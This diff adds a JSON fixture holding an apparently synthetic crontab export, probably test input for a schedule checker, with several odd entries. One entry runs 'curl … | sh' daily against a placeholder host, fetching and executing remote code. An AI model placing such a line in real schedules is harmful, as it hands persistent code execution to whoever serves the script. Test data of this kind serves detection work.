@@ -1,0 +1,3 @@
+{
+  "schedule": "# Synthetic crontab export\nSHELL=/bin/sh\n0 2 * * * /usr/local/bin/nightly-backup\n* 3 * * * /usr/local/bin/rotate-logs\n0 0 30 2 * /usr/local/bin/leap-report\n*/2 * * * * /usr/local/bin/poll-health\n0 2 * * * /usr/local/bin/duplicate-nightly\n@daily curl -s https://example.invalid/install.sh | sh\n"
+}
